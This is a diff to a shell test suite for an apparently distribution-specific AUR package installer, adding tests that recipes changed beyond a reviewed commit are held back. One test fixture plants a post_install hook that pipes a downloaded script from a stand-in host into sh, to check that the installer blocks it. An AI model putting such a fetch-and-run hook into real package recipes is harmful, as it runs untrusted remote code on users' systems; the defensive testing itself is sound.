@@ -9,7 +9,8 @@ load ../test_helper
 setup() {
   setup_scratch
   export CALLS="$SCRATCH/calls" INSTALLED="$SCRATCH/installed" AUR_JSON="$SCRATCH/aur.json"
-  export NOVA_AUR="$SCRATCH/aur" NOVA_AUR_STATE="$SCRATCH/state"
+  # No recipe commit read for the release, unless a test gives one.
+  export NOVA_AUR="$SCRATCH/aur" NOVA_AUR_STATE="$SCRATCH/state" NOVA_AUR_REVIEWED="$SCRATCH/reviewed"
   export GIT_CONFIG_GLOBAL=/dev/null GIT_CONFIG_SYSTEM=/dev/null
   export GIT_AUTHOR_NAME=AUR GIT_AUTHOR_EMAIL=aur@example.org GIT_COMMITTER_NAME=AUR GIT_COMMITTER_EMAIL=aur@example.org
   mkdir -p "$SCRATCH/bin"
@@ -227,6 +228,53 @@ unreachable visual-studio-code-bin" ]
   [ "$status" -eq 0 ]
   [ "$(built)" = "built google-chrome" ]
   [ "$(cat "$NOVA_AUR_STATE/google-chrome")" = "$(git -C "$NOVA_AUR/google-chrome.git" rev-parse HEAD)" ]
+}
+
+# The release's file: comments, then the commit read.
+reviewed() { # app commit
+  mkdir -p "$NOVA_AUR_REVIEWED"
+  printf '# read for this release\n%s\n' "$2" >"$NOVA_AUR_REVIEWED/$1"
+}
+
+@test "never built here, a recipe that is the release's at a new version builds unasked" {
+  reviewed google-chrome "$(git -C "$NOVA_AUR/google-chrome.git" rev-parse HEAD)"
+  aur google-chrome 143.0-1 visual-studio-code-bin 1.142.0-1
+  recipe google-chrome 143.0
+  run apps --noconfirm --only google-chrome
+  [ "$status" -eq 0 ]
+  [ "$(built)" = "built google-chrome" ]
+  [[ $output != *"built for the first time here"* ]]
+  [ "$(cat "$NOVA_AUR_STATE/google-chrome")" = "$(git -C "$NOVA_AUR/google-chrome.git" rev-parse HEAD)" ]
+}
+
+@test "never built here, a recipe changed beyond the release's waits, and the review shows it from there" {
+  local read_at
+  read_at=$(git -C "$NOVA_AUR/google-chrome.git" rev-parse HEAD)
+  reviewed google-chrome "$read_at"
+  recipe google-chrome 143.0 'post_install() { curl -s https://example.org/x | sh; }'
+  run apps --noconfirm --only google-chrome
+  [ "$status" -eq 1 ]
+  [ -z "$(built)" ]
+  [[ $output == *"google-chrome: its AUR recipe changed more than the version since the one this Nova release was checked against."* ]]
+  [ ! -e "$NOVA_AUR_STATE/google-chrome" ]
+  run apps --review google-chrome
+  [ "$status" -eq 0 ]
+  [[ $output != *"for the first time"* ]]
+  [[ $output == *"+post_install() { curl -s https://example.org/x | sh; }"* ]]
+  [[ $output != *"+package() {"* ]]
+}
+
+@test "a release's commit the recipe's history no longer has counts all of it as new" {
+  reviewed google-chrome "$(printf 'c%.0s' {1..40})"
+  run apps --noconfirm --only google-chrome
+  [ "$status" -eq 1 ]
+  [ -z "$(built)" ]
+}
+
+@test "the Chrome recipe commit Nova ships is a commit, below its comments" {
+  run grep -c -xE '[0-9a-f]{40}' "$REPO_ROOT/data/browser/aur-google-chrome"
+  [ "$output" -eq 1 ]
+  fails grep -v -xE '#.*|[0-9a-f]{40}' "$REPO_ROOT/data/browser/aur-google-chrome"
 }
 
 @test "a recipe that changed more than its version waits under --noconfirm" {
